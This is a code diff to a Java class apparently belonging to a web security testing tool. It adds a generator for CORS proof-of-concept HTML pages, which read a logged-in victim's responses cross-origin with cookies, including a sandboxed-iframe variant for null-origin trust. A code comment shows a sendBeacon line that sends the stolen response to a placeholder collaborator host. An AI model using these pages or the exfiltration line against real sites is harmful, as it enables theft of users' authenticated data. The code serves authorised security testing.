@@ -153,4 +153,54 @@ public final class HavocLogic {
     public static boolean resetLike(String path) {
         return path.toLowerCase(Locale.ROOT).matches(".*(reset|forgot|recover|password|passwd|invite|verify|confirm|activation|magic).*");
     }
+
+    /**
+     * Proof-of-concept page for a CORS finding: reads the response cross-origin with the victim's cookies. Must be served from
+     * {@code origin} (or, for the null origin, from anywhere: it uses a sandboxed iframe). Values are embedded as JS string literals.
+     */
+    public static String corsPoc(String url, String method, String contentType, String body, String origin, boolean credentials) {
+        String m = method == null || method.isBlank() ? "GET" : method.toUpperCase();
+        boolean hasBody = body != null && !body.isEmpty() && !m.equals("GET") && !m.equals("HEAD");
+        StringBuilder js = new StringBuilder();
+        js.append("var u=").append(jsString(url)).append(";\n");
+        js.append("fetch(u,{method:").append(jsString(m)).append(",credentials:").append(jsString(credentials ? "include" : "omit"));
+        if (hasBody) {
+            js.append(",headers:{'Content-Type':").append(jsString(contentType == null ? "application/x-www-form-urlencoded" : contentType)).append("}");
+            js.append(",body:").append(jsString(body));
+        }
+        js.append("}).then(function(r){return r.text()}).then(function(t){\n")
+                .append("  document.getElementById('out').textContent=t;\n")
+                .append("  // To prove impact remotely, send it to a server you control, e.g.\n")
+                .append("  // navigator.sendBeacon('https://YOUR-COLLABORATOR/log',t);\n")
+                .append("}).catch(function(e){document.getElementById('out').textContent='Blocked: '+e});\n");
+        String title = "CORS proof of concept";
+        String note = "null".equals(origin)
+                ? "The server trusts the <code>null</code> origin: this page runs the request from a sandboxed iframe, whose origin is null. Host it anywhere."
+                : "Host this page on <code>" + htmlEsc(origin) + "</code> (an origin the server trusts), open it in a browser that is logged in to the target.";
+        String script = "<script>\n" + js + "</script>";
+        String inner = "<pre id=\"out\">Loading…</pre>" + script;
+        String bodyHtml = "null".equals(origin)
+                ? "<iframe sandbox=\"allow-scripts\" style=\"width:100%;height:70vh\" srcdoc=\"" + htmlEsc("<pre id=\"out\">Loading…</pre>" + script) + "\"></iframe>"
+                : inner;
+        return "<!DOCTYPE html>\n<html><head><meta charset=\"utf-8\"><title>" + title + "</title></head><body>\n<h1>" + title + "</h1>\n<p>"
+                + note + "</p>\n<p>Target: <code>" + htmlEsc(m + " " + url) + "</code></p>\n" + bodyHtml + "\n</body></html>\n";
+    }
+
+    static String jsString(String s) {
+        StringBuilder sb = new StringBuilder("'");
+        for (char c : String.valueOf(s).toCharArray()) {
+            if (c == '\'' || c == '\\') sb.append('\\').append(c);
+            else if (c == '<') sb.append("\\x3c");
+            else if (c == '>') sb.append("\\x3e");
+            else if (c == '\n') sb.append("\\n");
+            else if (c == '\r') sb.append("\\r");
+            else if (c < 0x20 || c == 0x2028 || c == 0x2029) sb.append(String.format("\\u%04x", (int) c));
+            else sb.append(c);
+        }
+        return sb.append('\'').toString();
+    }
+
+    static String htmlEsc(String s) {
+        return String.valueOf(s).replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;").replace("\"", "&quot;");
+    }
 }
